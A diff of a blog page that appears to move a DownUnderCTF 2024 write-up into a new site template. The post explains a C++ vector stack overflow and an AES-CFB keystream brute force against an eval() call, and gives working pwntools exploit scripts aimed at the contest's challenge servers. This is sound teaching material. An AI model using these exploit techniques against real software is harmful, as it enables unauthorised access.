@@ -1,479 +1,211 @@
 <!doctype html>
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-<html
-  class="not-ready lg:text-base"
-  style="--bg: #faf8f1"
-  lang="en-us"
->
-  <head>
+<html lang="en-us">
+<head>
   <meta charset="utf-8" />
-  <meta http-equiv="X-UA-Compatible" content="IE=edge" />
-  <meta
-    name="viewport"
-    content="width=device-width, initial-scale=1, shrink-to-fit=no"
-  />
-
-  
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
   <title>DUCTF writeup - Tech101</title>
-
-  
-  <meta name="theme-color" />
-
-  
-  
-  
-  
-  <meta name="description" content="walk through vector overflow" />
+  <meta name="description" content="DownUnderCTF writeups covering C++ std::vector buffer overflow (pwn), Python eval() jailbreak, and AES-CFB mode decryption." />
   <meta name="author" content="17wss" />
-  
-
-  
-  
-  
-  
-  
-  
-  <link rel="preload stylesheet" as="style" href="https://leo950413.github.io/main.min.css" />
-
-  
-  
-  
-  
-  
-  <link rel="preload" as="image" href="https://leo950413.github.io/theme.svg" />
-
-  
-  
-  
-  
-  <link rel="preload" as="image" href="https://raw.githubusercontent.com/leo950413/leo950413.github.io/refs/heads/master/3.jpg" />
-  
-  
-
-  
-  
-  <link rel="preload" as="image" href="https://leo950413.github.io/github.svg" />
-  
-  
-
-  
-  
-
-  
-  
-  
-  
-<link
-  rel="stylesheet"
-  href="https://cdn.jsdelivr.net/npm/katex@0.16.7/dist/katex.min.css"
-  integrity="sha384-3UiQGuEI4TTMaFmGIZumfRPtfKQ3trwQE2JgosJxCnGmQpL/lJdjpcHkaaFwHlcI"
-  crossorigin="anonymous"
-/>
-<script
-  defer
-  src="https://cdn.jsdelivr.net/npm/katex@0.16.7/dist/katex.min.js"
-  integrity="sha384-G0zcxDFp5LWZtDuRMnBkk3EphCK1lhEf4UEyEM693ka574TZGwo4IWwS6QLzM/2t"
-  crossorigin="anonymous"
-></script>
-<script
-  defer
-  src="https://cdn.jsdelivr.net/npm/katex@0.16.7/dist/contrib/auto-render.min.js"
-  integrity="sha384-+VBxd3r6XgURycqtZ117nYw44OOcIax56Z4dCRWbxyPt0Koah1uHoK0o4+/RRE05"
-  crossorigin="anonymous"
-></script>
-
-
-<script>
-  document.addEventListener('DOMContentLoaded', () =>
-    renderMathInElement(document.body, {
-      
-      
-      delimiters: [
-        { left: '$$', right: '$$', display: true },
-        { left: '$', right: '$', display: false },
-      ],
-      
-      throwOnError: false,
-    }),
-  );
-</script>
-
-  
-  
-  
-
-  
-  <link rel="icon" href="https://leo950413.github.io/favicon.ico" />
-  <link rel="apple-touch-icon" href="https://leo950413.github.io/apple-touch-icon.png" />
-
-  
-  <meta name="generator" content="Hugo 0.128.2">
-
-  
-  
-  
-  
-  
-
-
-  
-  
-  <meta itemprop="name" content="DUCTF writeup">
-  <meta itemprop="description" content="walk through vector overflow">
-  <meta itemprop="datePublished" content="2024-07-11T00:00:00+00:00">
-  <meta itemprop="dateModified" content="2024-07-11T00:00:00+00:00">
-  <meta itemprop="wordCount" content="582">
-  <meta itemprop="keywords" content="CTF Writeup,Pwn,Crypto">
-  
-  <meta property="og:url" content="https://leo950413.github.io/post/ductf-writeup/">
-  <meta property="og:site_name" content="Tech101">
-  <meta property="og:title" content="DUCTF writeup">
-  <meta property="og:description" content="walk through vector overflow">
-  <meta property="og:locale" content="en_us">
-  <meta property="og:type" content="article">
-    <meta property="article:section" content="post">
-    <meta property="article:published_time" content="2024-07-11T00:00:00+00:00">
-    <meta property="article:modified_time" content="2024-07-11T00:00:00+00:00">
-    <meta property="article:tag" content="CTF Writeup">
-    <meta property="article:tag" content="Pwn">
-    <meta property="article:tag" content="Crypto">
-
-  
-  
-  <meta name="twitter:card" content="summary">
-  <meta name="twitter:title" content="DUCTF writeup">
-  <meta name="twitter:description" content="walk through vector overflow">
-
-  
-  
-  
-  <link rel="canonical" href="https://leo950413.github.io/post/ductf-writeup/" />
-  
-  
+  <meta name="theme-color" content="#ffffff" />
+  <link rel="stylesheet" href="../../main.min.css" />
+  <link rel="icon" href="../../favicon.ico" />
+  <link rel="apple-touch-icon" href="../../apple-touch-icon.png" />
+  <link rel="canonical" href="https://17wss.github.io/post/ductf-writeup/" />
+  <link rel="alternate" type="application/rss+xml" href="../../index.xml" title="Tech101" />
+  <meta property="og:url" content="https://17wss.github.io/post/ductf-writeup/" />
+  <meta property="og:site_name" content="Tech101" />
+  <meta property="og:title" content="DUCTF writeup - Tech101" />
+  <meta property="og:description" content="DownUnderCTF writeups covering C++ std::vector buffer overflow (pwn), Python eval() jailbreak, and AES-CFB mode decryption." />
+  <meta property="og:type" content="article" />
+  <meta name="twitter:card" content="summary" />
+  <meta name="twitter:title" content="DUCTF writeup - Tech101" />
+  <meta name="twitter:description" content="DownUnderCTF writeups covering C++ std::vector buffer overflow (pwn), Python eval() jailbreak, and AES-CFB mode decryption." />
+  <meta property="article:published_time" content="2024-07-11T00:00:00+00:00" />
+  <meta property="article:modified_time" content="2024-07-11T00:00:00+00:00" />
+  <script defer src="../../site.js"></script>
 </head>
-
-  <body class="text-black duration-200 ease-out dark:text-white">
-    <header class="mx-auto flex h-[4.5rem] max-w-3xl px-8 lg:justify-center">
-  <div class="relative z-50 mr-auto flex items-center">
-    <a
-      class="-translate-x-[1px] -translate-y-[1px] text-2xl font-semibold"
-      href="https://leo950413.github.io/"
-      >Tech101</a
-    >
-    <div
-      class="btn-dark text-[0] ml-4 h-6 w-6 shrink-0 cursor-pointer [background:url(./theme.svg)_left_center/cover_no-repeat] dark:invert dark:[background-position:right]"
-      role="button"
-      aria-label="Dark"
-    ></div>
-  </div>
-
-  <div
-    class="btn-menu relative z-50 -mr-8 flex h-[4.5rem] w-[5rem] shrink-0 cursor-pointer flex-col items-center justify-center gap-2.5 lg:hidden"
-    role="button"
-    aria-label="Menu"
-  ></div>
-
-  
-
-  <script>
-    
-    const htmlClass = document.documentElement.classList;
-    setTimeout(() => {
-      htmlClass.remove('not-ready');
-    }, 10);
-
-    
-    const btnMenu = document.querySelector('.btn-menu');
-    btnMenu.addEventListener('click', () => {
-      htmlClass.toggle('open');
-    });
-
-    
-    const metaTheme = document.querySelector('meta[name="theme-color"]');
-    const lightBg = '#faf8f1'.replace(/"/g, '');
-    const setDark = (isDark) => {
-      metaTheme.setAttribute('content', isDark ? '#000' : lightBg);
-      htmlClass[isDark ? 'add' : 'remove']('dark');
-      localStorage.setItem('dark', isDark);
-    };
-
-    
-    const darkScheme = window.matchMedia('(prefers-color-scheme: dark)');
-    if (htmlClass.contains('dark')) {
-      setDark(true);
-    } else {
-      const darkVal = localStorage.getItem('dark');
-      setDark(darkVal ? darkVal === 'true' : darkScheme.matches);
-    }
-
-    
-    darkScheme.addEventListener('change', (event) => {
-      setDark(event.matches);
-    });
-
-    
-    const btnDark = document.querySelector('.btn-dark');
-    btnDark.addEventListener('click', () => {
-      setDark(localStorage.getItem('dark') !== 'true');
-    });
-  </script>
-
-  <div
-    class="nav-wrapper fixed inset-x-0 top-full z-40 flex h-full select-none flex-col justify-center pb-16 duration-200 dark:bg-black lg:static lg:h-auto lg:flex-row lg:!bg-transparent lg:pb-0 lg:transition-none"
-  >
-    
-    
-    <nav class="lg:ml-12 lg:flex lg:flex-row lg:items-center lg:space-x-6">
-      
-      <a
-        class="block text-center text-2xl leading-[5rem] lg:text-base lg:font-normal"
-        href="/random_post/"
-        >Random post</a
-      >
-      
+<body>
+  <header class="header" id="top">
+    <nav class="nav" aria-label="Primary">
+      <div class="logo">
+        <a href="../../">Tech101</a>
+      </div>
+      <ul id="menu">
+        <li><a href="../../post/"><span class="active">Posts</span></a></li>
+        <li><a href="../../tags/"><span>Tags</span></a></li>
+        <li><a href="../../random_post/"><span>Random</span></a></li>
+        <li><a href="../../index.xml"><span>RSS</span></a></li>
+      </ul>
     </nav>
-    
-
-    
-    <nav
-      class="mt-12 flex justify-center space-x-10 dark:invert lg:ml-12 lg:mt-0 lg:items-center lg:space-x-6"
-    >
-      
-      <a
-        class="h-8 w-8 text-[0] [background:var(--url)_center_center/cover_no-repeat] lg:h-6 lg:w-6"
-        style="--url: url(./github.svg)"
-        href="https://github.com/leo950413"
-        target="_blank"
-        rel="me"
-      >
-        github
-      </a>
-      
-    </nav>
-    
-  </div>
-</header>
-
-
-    <main
-      class="prose prose-neutral relative mx-auto min-h-[calc(100%-9rem)] max-w-3xl px-8 pb-16 pt-12 dark:prose-invert"
-    >
-      
-
-<article>
-  <header class="mb-16">
-    <h1 class="!my-0 pb-2.5">DUCTF writeup</h1>
-
-    
-    <div class="text-sm antialiased opacity-60">
-      
-      <time>Jul 11, 2024</time>
-      
-      
-      
-      
-    </div>
-    
   </header>
-
-  <section><h1 id="challenge-name-vector-overflow">Challenge Name: Vector overflow</h1>
+  <main class="main">
+    <article class="post-single source-page">
+      <header class="post-header">
+        <div class="source-back-row">
+          <a class="source-back-link" href="../">&larr; Back to posts</a>
+          <div class="source-actions">
+            <button type="button" class="source-download-btn" data-copy-link>Copy link</button>
+            <a class="source-download-btn" href="../../random_post/">Random post</a>
+          </div>
+        </div>
+        <h1 class="post-title">DUCTF writeup</h1>
+        <div class="post-description">DownUnderCTF writeups covering C++ std::vector buffer overflow (pwn), Python eval() jailbreak, and AES-CFB mode decryption.</div>
+        <div class="post-meta">
+          <time datetime="2024-07-11">Jul 11, 2024</time>
+          <span>&middot;</span>
+          <span>3 min read</span><span>&middot;</span><a class="post-source-link" href="../../tags/ctf-writeup/">#CTF Writeup</a> &middot; <a class="post-source-link" href="../../tags/pwn/">#Pwn</a> &middot; <a class="post-source-link" href="../../tags/crypto/">#Crypto</a>
+        </div>
+      </header>
+      <nav class="source-toc" aria-label="Table of contents">
+        <div class="source-toc-header">
+          <span>Sections</span>
+          <span class="source-toc-meta">6 entries</span>
+        </div>
+        <ul>
+          <li><a href="#solution"><code>Solution</code></a><span class="source-toc-meta">5 code blocks</span></li>
+          <li><a href="#solution-script"><code>Solution Script</code></a><span class="source-toc-meta">1 code block</span></li>
+          <li><a href="#brief-overview"><code>Brief overview</code></a><span class="source-toc-meta">1 code block</span></li>
+          <li><a href="#eval"><code>eval()</code></a><span class="source-toc-meta">1 code block</span></li>
+          <li><a href="#aes-cfb-mode"><code>AES CFB mode</code></a><span class="source-toc-meta">section 5</span></li>
+          <li><a href="#solution-scripts"><code>Solution scripts</code></a><span class="source-toc-meta">1 code block</span></li>
+        </ul>
+      </nav>
+      <div class="post-content">
+<h1 id="challenge-name-vector-overflow">Challenge Name: Vector overflow</h1>
 <h2 id="solution">Solution</h2>
 <p>At first glance at the code, there is an obvious buffer overflow in the input function:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-c++" data-lang="c++"><span style="display:flex;"><span>    <span style="color:#66d9ef">char</span> buf[<span style="color:#ae81ff">16</span>];
-</span></span><span style="display:flex;"><span>    std<span style="color:#f92672">::</span>cin <span style="color:#f92672">&gt;&gt;</span> buf;
-</span></span></code></pre></div><p>The final goal is to overwrite the vector, pass the check function, and get the flag. After some searching on the stack, I found that the stack looks like this:</p>
-<pre tabindex="0"><code>buffer -&gt; the address point to vector string -&gt; 4 byte of \x00 -&gt; the address point to the end of the vecotr string
-</code></pre><p>In my first try, I crafted the payload like this:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#e6db74">&#34;DUCTF&#34;</span> <span style="color:#f92672">+</span> <span style="color:#e6db74">&#34;</span><span style="color:#ae81ff">\x00</span><span style="color:#e6db74">&#34;</span> <span style="color:#f92672">+</span> <span style="color:#e6db74">&#34;A&#34;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">11</span> <span style="color:#f92672">+</span> p64(the_address_to_buffer)
-</span></span></code></pre></div><p>But it didn&rsquo;t work somehow, so I opened up GDB to figure out why.It turned out hat the code actually does a length check:</p>
-<pre tabindex="0"><code>=&gt; 0x00000000004013eb &lt;+83&gt;:    call   0x4016e2 &lt;_ZNKSt6vectorIcSaIcEE4sizeEv&gt;
+<div class="source-block-meta">c++ · 2 lines</div>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-c++" data-lang="c++"><span class="line">    <span class="kt">char</span> buf[<span class="mi">16</span>];
+</span><span class="line">    std<span class="o">::</span>cin <span class="k">&gt;&gt;</span> buf;
+</span></code></pre></div><p>The final goal is to overwrite the vector, pass the check function, and get the flag. After some searching on the stack, I found that the stack looks like this:</p>
+<div class="source-block-meta">text · 1 line</div>
+<div class="highlight"><pre tabindex="0" class="chroma"><code>buffer -&gt; the address point to vector string -&gt; 4 byte of \x00 -&gt; the address point to the end of the vecotr string
+</code></pre></div><p>In my first try, I crafted the payload like this:</p>
+<div class="source-block-meta">python · 1 line</div>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="s">&#34;DUCTF&#34;</span> <span class="o">+</span> <span class="s">&#34;</span><span class="mi">\x00</span><span class="s">&#34;</span> <span class="o">+</span> <span class="s">&#34;A&#34;</span> <span class="o">*</span> <span class="mi">11</span> <span class="k">+</span> p64(the_address_to_buffer)
+</span></code></pre></div><p>But it didn&rsquo;t work somehow, so I opened up GDB to figure out why.It turned out hat the code actually does a length check:</p>
+<div class="source-block-meta">asm · 2 lines</div>
+<div class="highlight"><pre tabindex="0" class="chroma"><code>=&gt; 0x00000000004013eb &lt;+83&gt;:    call   0x4016e2 &lt;_ZNKSt6vectorIcSaIcEE4sizeEv&gt;
    0x00000000004013f0 &lt;+88&gt;:    cmp    rax,0x5
-</code></pre><p>On the <a href="https://rusefi.com/docs/unit_tests_coverage/usr/include/c++/7/bits/stl_vector.h.gcov.html#668">source site</a> , I found a piece of code that demonstrates how it works.</p>
-<pre tabindex="0"><code>     668             :       /**  Returns the number of elements in the %vector.  */
+</code></pre></div><p>On the <a href="https://rusefi.com/docs/unit_tests_coverage/usr/include/c++/7/bits/stl_vector.h.gcov.html#668">source site</a> , I found a piece of code that demonstrates how it works.</p>
+<div class="source-block-meta">text · 5 lines</div>
+<div class="highlight"><pre tabindex="0" class="chroma"><code>     668             :       /**  Returns the number of elements in the %vector.  */
      669             :       size_type
      670        5939 :       size() const _GLIBCXX_NOEXCEPT
      671        5939 :       { return size_type(this-&gt;_M_impl._M_finish - this-&gt;_M_impl._M_start); }
      672             : 
-</code></pre><p>It actually just calculates the length between the two pointers on the stack. So if we replace the second pointer on the stack with the first pointer&rsquo;s value + 0x5, then it will pass the length check and get the flag.</p>
+</code></pre></div><p>It actually just calculates the length between the two pointers on the stack. So if we replace the second pointer on the stack with the first pointer&rsquo;s value + 0x5, then it will pass the length check and get the flag.</p>
 <h2 id="solution-script">Solution Script</h2>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>buffer <span style="color:#f92672">=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;DUCTF&#34;</span> <span style="color:#f92672">+</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;</span><span style="color:#ae81ff">\x00</span><span style="color:#e6db74">&#34;</span> <span style="color:#f92672">+</span><span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;A&#34;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">10</span>
-</span></span><span style="display:flex;"><span>memo_addr <span style="color:#f92672">=</span> p32(<span style="color:#ae81ff">0x4051e0</span>)
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">=</span> buffer <span style="color:#f92672">+</span> memo_addr <span style="color:#f92672">+</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;</span><span style="color:#ae81ff">\x00</span><span style="color:#e6db74">&#34;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">4</span> <span style="color:#f92672">+</span> p32(<span style="color:#ae81ff">0x4051e5</span>)
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>conn <span style="color:#f92672">=</span> connect(<span style="color:#e6db74">&#34;2024.ductf.dev&#34;</span>, <span style="color:#ae81ff">30013</span>)
-</span></span><span style="display:flex;"><span>conn<span style="color:#f92672">.</span>sendline(payload)
-</span></span><span style="display:flex;"><span>conn<span style="color:#f92672">.</span>interactive()
-</span></span></code></pre></div><h1 id="challenge-name-decrypt-then-evil">Challenge Name: Decrypt then evil</h1>
+<div class="source-block-meta">python · 13 lines</div>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="k">from</span> pwn <span class="k">import</span> <span class="o">*</span>
+</span><span class="line">
+</span><span class="line">
+</span><span class="line">buffer <span class="o">=</span> <span class="s">b</span><span class="s">&#34;DUCTF&#34;</span> <span class="o">+</span> <span class="s">b</span><span class="s">&#34;</span><span class="mi">\x00</span><span class="s">&#34;</span> <span class="o">+</span><span class="s">b</span><span class="s">&#34;A&#34;</span> <span class="o">*</span> <span class="mi">10</span>
+</span><span class="line">memo_addr <span class="o">=</span> p32(<span class="mi">0x4051e0</span>)
+</span><span class="line">
+</span><span class="line">payload <span class="o">=</span> buffer <span class="o">+</span> memo_addr <span class="o">+</span> <span class="s">b</span><span class="s">&#34;</span><span class="mi">\x00</span><span class="s">&#34;</span> <span class="o">*</span> <span class="mi">4</span> <span class="o">+</span> p32(<span class="mi">0x4051e5</span>)
+</span><span class="line">
+</span><span class="line">
+</span><span class="line">
+</span><span class="line">conn <span class="o">=</span> connect(<span class="s">&#34;2024.ductf.dev&#34;</span>, <span class="mi">30013</span>)
+</span><span class="line">conn<span class="k">.</span>sendline(payload)
+</span><span class="line">conn<span class="k">.</span>interactive()
+</span></code></pre></div><h1 id="challenge-name-decrypt-then-evil">Challenge Name: Decrypt then evil</h1>
 <h2 id="brief-overview">Brief overview</h2>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>        ct <span style="color:#f92672">=</span> bytes<span style="color:#f92672">.</span>fromhex(input(<span style="color:#e6db74">&#39;ct: &#39;</span>))
-</span></span><span style="display:flex;"><span>        aes <span style="color:#f92672">=</span> AES<span style="color:#f92672">.</span>new(KEY, AES<span style="color:#f92672">.</span>MODE_CFB, IV, segment_size<span style="color:#f92672">=</span><span style="color:#ae81ff">128</span>)
-</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">try</span>:
-</span></span><span style="display:flex;"><span>            print(eval(aes<span style="color:#f92672">.</span>decrypt(ct)))
-</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">except</span> <span style="color:#a6e22e">Exception</span>:
-</span></span><span style="display:flex;"><span>            print(<span style="color:#e6db74">&#39;invalid ct!&#39;</span>)
-</span></span></code></pre></div><p>This Python script uses the AES encryption algorithm in CFB (Cipher Feedback) mode to decrypt a ciphertext provided by the user, but the problem is that KEY and IV are two random value.</p>
+<div class="source-block-meta">python · 6 lines</div>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line">        ct <span class="o">=</span> bytes<span class="o">.</span>fromhex(input(<span class="s">&#39;ct: &#39;</span>))
+</span><span class="line">        aes <span class="o">=</span> AES<span class="o">.</span>new(KEY, AES<span class="o">.</span>MODE_CFB, IV, segment_size<span class="o">=</span><span class="mi">128</span>)
+</span><span class="line">        <span class="kd">try</span>:
+</span><span class="line">            print(eval(aes<span class="k">.</span>decrypt(ct)))
+</span><span class="line">        <span class="k">except</span> <span class="nf">Exception</span>:
+</span><span class="line">            print(<span class="s">&#39;invalid ct!&#39;</span>)
+</span></code></pre></div><p>This Python script uses the AES encryption algorithm in CFB (Cipher Feedback) mode to decrypt a ciphertext provided by the user, but the problem is that KEY and IV are two random value.</p>
 <h2 id="eval">eval()</h2>
 <blockquote>
 <p>The expression argument is parsed and evaluated as a Python expression (technically speaking, a condition list) using the globals and locals dictionaries as global and local namespace.</p>
 </blockquote>
 <p>According to the documentation , eval() can access locals , which is what we want , so the overall solution is to brute-force for 4 byte make the decrypt output <!-- raw HTML omitted -->FLAG<!-- raw HTML omitted --> , so print(eva(&ldquo;FLAG&rdquo;)) will print the flag value. One way we can solve the problem is to make output value all numeric character, then eval()  will treat it as interger, and output the value instead of throwing error.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>print(eval(<span style="color:#e6db74">&#34;1234&#34;</span>))
-</span></span><span style="display:flex;"><span>print(eval(<span style="color:#e6db74">&#34; 1234&#34;</span>))
-</span></span></code></pre></div><p>The above two statement all output same string <!-- raw HTML omitted -->1234<!-- raw HTML omitted --> , while we brute force the problem , we must consider the output length match the input legth.</p>
+<div class="source-block-meta">python · 2 lines</div>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line">print(eval(<span class="s">&#34;1234&#34;</span>))
+</span><span class="line">print(eval(<span class="s">&#34; 1234&#34;</span>))
+</span></code></pre></div><p>The above two statement all output same string <!-- raw HTML omitted -->1234<!-- raw HTML omitted --> , while we brute force the problem , we must consider the output length match the input legth.</p>
 <h2 id="aes-cfb-mode">AES CFB mode</h2>
 <p><img src="./images/CFB-Decryption.png" alt="CFB mode">
 As the picture shows, CFB mode first uses AES to encrypt the IV with the key, then XORs the plaintext with the output. Regardless of the IV and key, the encryption output will be 16 bytes. Because we only want <!-- raw HTML omitted -->FLAG<!-- raw HTML omitted --> , therefore we don&rsquo;t need to know all 16 bytes, 4 bytes will be enough.</p>
 <h2 id="solution-scripts">Solution scripts</h2>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> pwn
-</span></span><span style="display:flex;"><span><span style="color:#f92672">import</span> random
-</span></span><span style="display:flex;"><span><span style="color:#75715e">#io = pwn.process([&#34;python3&#34;, &#34;decrypt-then-eval.py&#34;])</span>
-</span></span><span style="display:flex;"><span>io <span style="color:#f92672">=</span> pwn<span style="color:#f92672">.</span>remote(<span style="color:#e6db74">&#39;2024.ductf.dev&#39;</span>, <span style="color:#ae81ff">30020</span>)
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;&#34;</span>
-</span></span><span style="display:flex;"><span>enc <span style="color:#f92672">=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;&#34;</span>
-</span></span><span style="display:flex;"><span>res <span style="color:#f92672">=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;&#34;</span>
-</span></span><span style="display:flex;"><span><span style="color:#66d9ef">while</span> len(res) <span style="color:#f92672">&lt;</span> <span style="color:#ae81ff">4</span>:
-</span></span><span style="display:flex;"><span>        i <span style="color:#f92672">=</span> random<span style="color:#f92672">.</span>randint(<span style="color:#ae81ff">0</span> ,<span style="color:#ae81ff">255</span>)
-</span></span><span style="display:flex;"><span>        tmp <span style="color:#f92672">=</span> payload <span style="color:#f92672">+</span> bytes([i])
-</span></span><span style="display:flex;"><span>        io<span style="color:#f92672">.</span>recv()
-</span></span><span style="display:flex;"><span>        io<span style="color:#f92672">.</span>sendline(tmp<span style="color:#f92672">.</span>hex()<span style="color:#f92672">.</span>encode())
-</span></span><span style="display:flex;"><span>        res <span style="color:#f92672">=</span> io<span style="color:#f92672">.</span>recvline()[:<span style="color:#f92672">-</span><span style="color:#ae81ff">1</span>]
-</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">if</span> all(i <span style="color:#f92672">in</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;123456789&#39;</span> <span style="color:#66d9ef">for</span> i <span style="color:#f92672">in</span> res) <span style="color:#f92672">and</span> len(res) <span style="color:#f92672">==</span> len(tmp): <span style="color:#75715e"># prevent space or some wierd character</span>
-</span></span><span style="display:flex;"><span>            enc <span style="color:#f92672">=</span> res
-</span></span><span style="display:flex;"><span>            payload <span style="color:#f92672">+=</span> bytes([i])
-</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">else</span>:
-</span></span><span style="display:flex;"><span>            res <span style="color:#f92672">=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;&#34;</span>
-</span></span><span style="display:flex;"><span>io<span style="color:#f92672">.</span>recv()
-</span></span><span style="display:flex;"><span>IV_ENC <span style="color:#f92672">=</span> pwn<span style="color:#f92672">.</span>xor(enc , payload)
-</span></span><span style="display:flex;"><span>cipher <span style="color:#f92672">=</span> pwn<span style="color:#f92672">.</span>xor(IV_ENC , <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;FLAG&#34;</span>)[:<span style="color:#ae81ff">4</span>]
-</span></span><span style="display:flex;"><span>print(cipher<span style="color:#f92672">.</span>hex())
-</span></span><span style="display:flex;"><span>io<span style="color:#f92672">.</span>sendline(cipher<span style="color:#f92672">.</span>hex()<span style="color:#f92672">.</span>encode())
-</span></span><span style="display:flex;"><span>io<span style="color:#f92672">.</span>interactive()
-</span></span></code></pre></div></section>
+<div class="source-block-meta">python · 26 lines</div>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="k">import</span> pwn
+</span><span class="line"><span class="k">import</span> random
+</span><span class="line"><span class="c1">#io = pwn.process([&#34;python3&#34;, &#34;decrypt-then-eval.py&#34;])</span>
+</span><span class="line">io <span class="o">=</span> pwn<span class="o">.</span>remote(<span class="s">&#39;2024.ductf.dev&#39;</span>, <span class="mi">30020</span>)
+</span><span class="line">
+</span><span class="line">
+</span><span class="line">payload <span class="o">=</span> <span class="s">b</span><span class="s">&#34;&#34;</span>
+</span><span class="line">enc <span class="o">=</span> <span class="s">b</span><span class="s">&#34;&#34;</span>
+</span><span class="line">res <span class="o">=</span> <span class="s">b</span><span class="s">&#34;&#34;</span>
+</span><span class="line"><span class="k">while</span> len(res) <span class="o">&lt;</span> <span class="mi">4</span>:
+</span><span class="line">        i <span class="o">=</span> random<span class="o">.</span>randint(<span class="mi">0</span> ,<span class="mi">255</span>)
+</span><span class="line">        tmp <span class="o">=</span> payload <span class="k">+</span> bytes([i])
+</span><span class="line">        io<span class="k">.</span>recv()
+</span><span class="line">        io<span class="o">.</span>sendline(tmp<span class="o">.</span>hex()<span class="k">.</span>encode())
+</span><span class="line">        res <span class="o">=</span> io<span class="o">.</span>recvline()[:<span class="o">-</span><span class="mi">1</span>]
+</span><span class="line">        <span class="k">if</span> all(i <span class="k">in</span> <span class="s">b</span><span class="s">&#39;123456789&#39;</span> <span class="k">for</span> i <span class="k">in</span> res) <span class="k">and</span> len(res) <span class="o">==</span> len(tmp): <span class="c1"># prevent space or some wierd character</span>
+</span><span class="line">            enc <span class="k">=</span> res
+</span><span class="line">            payload <span class="k">+=</span> bytes([i])
+</span><span class="line">        <span class="kd">else</span>:
+</span><span class="line">            res <span class="o">=</span> <span class="s">b</span><span class="s">&#34;&#34;</span>
+</span><span class="line">io<span class="k">.</span>recv()
+</span><span class="line">IV_ENC <span class="o">=</span> pwn<span class="k">.</span>xor(enc , payload)
+</span><span class="line">cipher <span class="o">=</span> pwn<span class="o">.</span>xor(IV_ENC , <span class="s">b</span><span class="s">&#34;FLAG&#34;</span>)[:<span class="mi">4</span>]
+</span><span class="line">print(cipher<span class="k">.</span>hex())
+</span><span class="line">io<span class="o">.</span>sendline(cipher<span class="o">.</span>hex()<span class="k">.</span>encode())
+</span><span class="line">io<span class="k">.</span>interactive()
+</span></code></pre></div>
+      </div>
 
-  
-  
-  <footer class="mt-12 flex flex-wrap">
-     
-    <a
-      class="mb-1.5 mr-1.5 rounded-lg bg-black/[3%] px-5 py-1.5 no-underline dark:bg-white/[8%]"
-      href="https://leo950413.github.io/tags/ctf-writeup"
-      >CTF writeup</a
-    >
-     
-    <a
-      class="mb-1.5 mr-1.5 rounded-lg bg-black/[3%] px-5 py-1.5 no-underline dark:bg-white/[8%]"
-      href="https://leo950413.github.io/tags/pwn"
-      >Pwn</a
-    >
-     
-    <a
-      class="mb-1.5 mr-1.5 rounded-lg bg-black/[3%] px-5 py-1.5 no-underline dark:bg-white/[8%]"
-      href="https://leo950413.github.io/tags/crypto"
-      >Crypto</a
-    >
-    
+      <footer class="post-footer">
+        <ul class="post-tags">
+          <li><a href="../../tags/ctf-writeup/">CTF Writeup</a></li>
+          <li><a href="../../tags/pwn/">Pwn</a></li>
+          <li><a href="../../tags/crypto/">Crypto</a></li>
+        </ul>
+      <nav class="paginav" aria-label="Post navigation">
+        <a class="prev" href="../c-class-note/"><span class="title">&larr; Newer</span><span class="label">Low-Level std::cout and Integer Promotion in C</span></a>
+        <a class="next" href="../my-first-post/"><span class="title">Older &rarr;</span><span class="label">在Windows上使用Hugo + Github Page架設personal blog</span></a>
+      </nav>
+      </footer>
+
+      <section class="comments-section" aria-label="Comments">
